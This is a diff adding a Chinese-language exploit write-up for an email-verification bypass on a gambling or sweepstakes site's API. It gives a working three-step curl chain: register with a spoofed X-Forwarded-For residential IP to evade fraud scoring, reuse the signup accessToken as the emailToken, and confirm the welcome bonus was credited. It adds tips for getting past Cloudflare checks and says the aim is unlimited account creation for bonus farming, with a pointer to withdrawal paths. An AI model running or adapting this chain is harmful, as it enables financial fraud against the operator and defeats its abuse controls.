@@ -1,0 +1,45 @@
+## 漏洞本质
+GET /api/v1/user/verify-email 的 emailToken query 参数不校验任何"邮件签发令牌"：服务端把传入字符串直接交给 jwt.verify()，只要是一个本站签名的有效 JWT（即注册响应里就下发的普通 accessToken）就判邮箱已验证。效果链：注册即得 accessToken → 不碰邮箱一步完成 verify-email → welcome 奖励真实入账（+50000 GC / +3 BSC）。可无限造号刷 welcome 奖励。
+
+## 前置条件
+- 目标开放注册且注册响应直接下发 accessToken（本类奖励/博彩站常见）。
+- 注册邮箱域在目标白名单内（参考目标为 gmail/yahoo/outlook/hotmail/icloud）。
+- 请求需带主域 Origin/Referer + 浏览器 UA 过 Cloudflare 门禁。
+- 注册侧若被 IP 风控拦（ipqualityscore），带 X-Forwarded-For: <干净美国住宅 IP>（服务端采信该头，见同库 signup XFF 条目）。
+- 全程不需要邮箱所有权：不收邮件、不填验证码、不点邮件链接。
+
+## 复现（三步，curl）
+# ① 注册，记下响应里的 accessToken 与 userId（用户名/邮箱加时间戳避免撞重）
+curl -s -X POST "https://api.<主域>/api/v1/user/sign-up" \
+  -H 'Content-Type: application/json' \
+  -H 'Origin: https://<主域>' -H 'Referer: https://<主域>/' \
+  -H 'X-Forwarded-For: 73.162.55.55' \
+  -d '{"username":"qa1793963433767","password":"Passw0rd!23","firstName":"Ana","lastName":"Lee","email":"qa1793963433767@gmail.com","language":"EN","dateOfBirth":"1990-01-01","phone":"3055550144","phoneCode":"+1","acceptTerms":true}'
+# → HTTP 200 {"data":{"success":true,"accessToken":"eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9...","message":"Verification email sent.","userId":21410}}
+
+# ② 关键一步：把第①步的 accessToken 原样当 emailToken 提交（不是邮件链接里的 token；无 Cookie、无 Authorization）
+curl -s "https://api.<主域>/api/v1/user/verify-email?emailToken=<第①步 accessToken>" \
+  -H 'User-Agent: Mozilla/5.0 (Macintosh; Intel Mac OS X 10_15_7) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0.0.0 Safari/537.36' \
+  -H 'Origin: https://<主域>' -H 'Referer: https://<主域>/'
+# → HTTP 200 {"data":{"success":true,"isPhoneVerified":false,"link":"https://<主域>/en/login?emailVerified=true","accessToken":"<新JWT>"},"errors":[]}
+
+# ③ 用第②步返回的新 accessToken 查钱包，确认奖励已真实入账
+curl -s "https://api.<主域>/api/v1/user" -H "Authorization: Bearer <新JWT>"
+# → HTTP 200 userWallet=[{"balance":"50300.00","currencyCode":"GC"},{"balance":"3.00","currencyCode":"BSC"},{"balance":"0.00","currencyCode":"PSC"},{"balance":"0.00","currencyCode":"RSC"}]
+#   （注册基线 GC=300、BSC=0 ⇒ +50000 GC welcome、+3 BSC）
+
+## 判据
+- 第②步返回 success:true 且签发新 accessToken ⇒ 邮箱验证直通成立。
+- 第③步 GC/BSC 余额较注册基线上涨 welcome 数额 ⇒ 奖励已真实到账（不是仅接口返回成功）。
+- 对照组（确认根因）：不带 emailToken、或改传 ?token= / ?email_token= → HTTP 500 "jwt must be provided"，说明服务端只读 emailToken 且未校验邮件来源/aud/typ，任何本站签名 JWT 都能过。
+
+## 失败时的常见原因
+- 第②步 401 InvalidToken(3025)：token 已被轮换——验证成功后旧 accessToken 立即失效（单会话），必须用第①步刚拿到的 token，不要复用旧脚本里缓存的 token。
+- 500 "jwt must be provided"：参数名写错，只认 emailToken。
+- 注册就 403 USER_STATE_BLOCKED：被 ipqs 风控拦，先用同库 signup XFF 条目确认 X-Forwarded-For 采信并换干净住宅 IP。
+- 403/503 challenge：Cloudflare 门禁，补齐主域 Origin/Referer + 浏览器 UA。
+- welcome 未入账：账号不满足站方前置（如创建满时长、目标钱包余额为 0 的门槛，见同库 faucet 条目）或奖励发放在其他币种。
+
+## 危害与注意
+- 可无限造号批量刷 welcome 奖励；每个账号验证后旧会话被吊销（单会话模型）。
+- 币种注意：BSC 与 RSC/PSC 是不同币种，参考目标中 BSC 不可直接提现；出金面需另查 redemptions/withdraw 链路。
